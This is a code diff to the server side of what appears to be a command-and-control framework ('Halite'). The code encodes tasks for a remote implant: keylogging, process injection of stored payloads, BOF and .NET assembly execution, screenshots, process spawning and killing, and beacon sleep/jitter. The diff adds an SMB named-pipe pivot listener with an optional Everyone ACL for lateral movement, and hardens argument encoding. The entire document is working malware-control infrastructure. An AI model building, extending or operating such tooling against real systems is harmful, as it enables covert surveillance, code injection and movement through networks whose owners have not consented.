@@ -127,6 +127,11 @@ module Halite
     UPLOAD_OVERWRITE = 0x01_u32 # upload: clobber an existing file
     UPLOAD_HIDDEN    = 0x02_u32 # upload: mark the written file hidden
     SCREENSHOT_JPEG  = 0x02_u32 # screenshot: JPEG (default PNG)
+    # Pivot reuses TK_FLAGS per task type: no bit means the legacy TCP
+    # listener, while SMB selects the named-pipe listener. ALLOW_ALL is the
+    # optional Everyone ACL for the pipe server.
+    PIVOT_SMB       = 0x02_u32
+    PIVOT_ALLOW_ALL = 0x01_u32
 
     # Task type codes = 0-based index into the implant's wire.h enum; the
     # order is pinned by models.cr TASK_TYPES and must stay in sync with
@@ -356,19 +361,28 @@ module Halite
         next unless tag == CI_RELAY
         rel_id = nil
         frame = nil
-        Reader.new(val).each do |inner_tag, inner_val|
-          case inner_tag
-          when REL_ID
-            # A wrong-width REL_ID skips the whole record (the parent's
-            # own session is unaffected); values above Int64::MAX clamp
-            # to nil for the same reason.
-            begin
-              u = get_u64(inner_val)
-              rel_id = u <= Int64::MAX.to_u64 ? u.to_i64 : nil
-            rescue Error
+        begin
+          Reader.new(val).each do |inner_tag, inner_val|
+            case inner_tag
+            when REL_ID
+              # A wrong-width REL_ID skips the whole record (the parent's
+              # own session is unaffected); values above Int64::MAX clamp
+              # to nil for the same reason.
+              begin
+                u = get_u64(inner_val)
+                rel_id = u <= Int64::MAX.to_u64 ? u.to_i64 : nil
+              rescue Error
+              end
+            when REL_FRAME then frame = inner_val
             end
-          when REL_FRAME then frame = inner_val
           end
+        rescue Error
+          # A truncated/malformed inner TLV stream skips that record only
+          # (the per-record tolerance promised above); the OUTER walk is
+          # already proven well-formed — parse_checkin walked the same
+          # body successfully before this runs.
+          rel_id = nil
+          frame = nil
         end
         relays << RelayRecord.new(rel_id.to_i64!, frame) if rel_id && frame
       end
@@ -464,6 +478,17 @@ module Halite
       TASK_TYPES.index(type).try(&.to_u8)
     end
 
+    # A task-arg integer -> wire u32. Creation-time validation
+    # (api.cr validate_task_args) pins the documented ranges; the clamp
+    # is the defensive second line — a hand-edited or pre-validation DB
+    # row must not wrap into a garbage wire value. NB: Crystal's
+    # `to_u32!` WRAPS on overflow (it does not raise), so the old
+    # `as_i!.to_u32!` path turned an out-of-range arg into a silently
+    # different number on the wire.
+    private def self.arg_u32(value : Int) : UInt32
+      value.clamp(0_i64, UInt32::MAX.to_i64).to_u32
+    end
+
     # ---- response building -----------------------------------------------------
 
     # Parsed response frame (spec helper + implant-parity checks): the
@@ -552,18 +577,18 @@ module Halite
           flags = 0_u32
           flags |= SCREENSHOT_JPEG if args["format"]?.try &.as_s? == "jpeg"
           w.put_u32 TK_FLAGS, flags unless flags == 0_u32
-          if (q = args["quality"]?.try &.as_i?)
-            w.put_u32 TK_QUALITY, q.to_u32!
+          if (q = args["quality"]?.try &.as_i64?)
+            w.put_u32 TK_QUALITY, arg_u32(q)
           end
         when "spawnas"
-          if (pid = args["pid"]?.try &.as_i?)
-            w.put_u32 TK_PID, pid.to_u32!
+          if (pid = args["pid"]?.try &.as_i64?)
+            w.put_u32 TK_PID, arg_u32(pid)
           end
           w.put_str TK_PATH, path if path
           put_arg_list w, args["args"]?
         when "killproc"
-          if (pid = args["pid"]?.try &.as_i?)
-            w.put_u32 TK_PID, pid.to_u32!
+          if (pid = args["pid"]?.try &.as_i64?)
+            w.put_u32 TK_PID, arg_u32(pid)
           end
         when "keylog"
           # args.action rides TK_PATH (the primary-string slot, like
@@ -574,37 +599,57 @@ module Halite
           if (action = args["action"]?.try &.as_s?)
             w.put_str TK_PATH, action
           end
-          if (interval = args["interval"]?.try &.as_i?)
-            w.put_u32 TK_SECONDS, interval.to_u32!
+          if (interval = args["interval"]?.try &.as_i64?)
+            w.put_u32 TK_SECONDS, arg_u32(interval)
           end
-          if (max = args["max"]?.try &.as_i?)
-            w.put_u32 TK_QUALITY, max.to_u32!
+          if (max = args["max"]?.try &.as_i64?)
+            w.put_u32 TK_QUALITY, arg_u32(max)
           end
         when "pivot"
-          # The listener bind address rides TK_PATH (the primary-string
-          # slot; routes.cr validate_pivot_args defaults it to 127.0.0.1)
-          # and the port REUSES TK_PID — the keylog precedent: plain
-          # per-task-type slots, no new tags. An absent port fails the
-          # task on the implant (pivot_start sees 0).
-          if (bind = args["bind"]?.try &.as_s?)
-            w.put_str TK_PATH, bind
-          end
-          if (port = args["port"]?.try &.as_i?)
-            w.put_u32 TK_PID, port.to_u32!
+          # TCP keeps its original mapping: bind in TK_PATH and port in
+          # TK_PID. SMB uses TK_PATH for the complete pipe path and the
+          # per-task PIVOT_SMB/PIVOT_ALLOW_ALL bits in TK_FLAGS; no new wire
+          # tags are needed. An absent type is TCP for old queued tasks.
+          requested_type = args["type"]?.try &.as_s?
+          type = requested_type || (args["pipe"]?.try(&.as_s?) ? "smb" : "tcp")
+          if type == "smb"
+            if (pipe = args["pipe"]?.try &.as_s?)
+              w.put_str TK_PATH, pipe
+            end
+            # Keep the endpoint in the legacy primary-string slot and carry
+            # the selector as an argument too. Implants accepting either the
+            # typed string form or the flag form therefore behave identically.
+            w.put_str TK_ARG, "smb"
+            flags = PIVOT_SMB
+            if args["allow_all"]?.try &.as_bool?
+              w.put_str TK_ARG, "allow_all"
+              flags |= PIVOT_ALLOW_ALL
+            end
+            w.put_u32 TK_FLAGS, flags
+          else
+            if (bind = args["bind"]?.try &.as_s?)
+              w.put_str TK_PATH, bind
+            end
+            if (port = args["port"]?.try &.as_i64?)
+              w.put_u32 TK_PID, arg_u32(port)
+            end
+            # Untyped tasks are the legacy wire format. An explicit typed TCP
+            # task carries its selector without changing bind/port slots.
+            w.put_str TK_ARG, "tcp" if requested_type == "tcp"
           end
         when "sleep"
-          if (secs = args["seconds"]?.try &.as_i?)
-            w.put_u32 TK_SECONDS, secs.to_u32!
+          if (secs = args["seconds"]?.try &.as_i64?)
+            w.put_u32 TK_SECONDS, arg_u32(secs)
           end
-          if (jit = args["jitter"]?.try &.as_i?)
-            w.put_u32 TK_JITTER, jit.to_u32!
+          if (jit = args["jitter"]?.try &.as_i64?)
+            w.put_u32 TK_JITTER, arg_u32(jit)
           end
         when "inject"
           if (method = args["method"]?.try &.as_s?)
             w.put_str TK_PATH, method
           end
-          if (pid = args["pid"]?.try &.as_i?)
-            w.put_u32 TK_PID, pid.to_u32!
+          if (pid = args["pid"]?.try &.as_i64?)
+            w.put_u32 TK_PID, arg_u32(pid)
           end
           # The blob to inject rides as raw bytes. Task creation pins
           # exactly ONE source (routes.cr validate_inject_args):
@@ -616,8 +661,8 @@ module Halite
           # DB (the client matches task events by args). A missing
           # file or bad base64 just omits TK_DATA; the implant fails
           # the task gracefully rather than the whole response frame.
-          if (payload_id = args["payload_id"]?.try &.as_i?)
-            artifact = Builder.payload_file(payload_id.to_i64, "bin")
+          if (payload_id = args["payload_id"]?.try &.as_i64?)
+            artifact = Builder.payload_file(payload_id, "bin")
             w.put_tlv TK_DATA, File.read(artifact).to_slice if File.file?(artifact)
           elsif (b64 = args["data_b64"]?.try &.as_s?)
             begin
@@ -638,8 +683,8 @@ module Halite
           # missing row or bad base64 just omits TK_DATA; the implant
           # fails the task gracefully rather than the whole response
           # frame. argv rides the repeated TK_ARG list.
-          if (bof_id = args["bof_id"]?.try &.as_i?)
-            if (bytes = Halite.store.bof_bytes(bof_id.to_i64))
+          if (bof_id = args["bof_id"]?.try &.as_i64?)
+            if (bytes = Halite.store.bof_bytes(bof_id))
               w.put_tlv TK_DATA, bytes.to_slice
             end
           elsif (b64 = args["data_b64"]?.try &.as_s?)
@@ -679,8 +724,8 @@ module Halite
           if (mode = args["mode"]?.try &.as_s?)
             w.put_str TK_PATH, mode
           end
-          if (dotnet_id = args["dotnet_id"]?.try &.as_i?)
-            if (bytes = Halite.store.dotnet_bytes(dotnet_id.to_i64))
+          if (dotnet_id = args["dotnet_id"]?.try &.as_i64?)
+            if (bytes = Halite.store.dotnet_bytes(dotnet_id))
               w.put_tlv TK_DATA, bytes.to_slice
             end
           elsif (b64 = args["data_b64"]?.try &.as_s?)
@@ -700,8 +745,8 @@ module Halite
           if (action = args["action"]?.try &.as_s?)
             w.put_str TK_PATH, action
           end
-          if (num = args["pid"]?.try &.as_i? || args["slot"]?.try &.as_i?)
-            w.put_u32 TK_PID, num.to_u32!
+          if (num = args["pid"]?.try &.as_i64? || args["slot"]?.try &.as_i64?)
+            w.put_u32 TK_PID, arg_u32(num)
           end
           if (label = args["label"]?.try &.as_s?)
             w.put_str TK_ARG, label
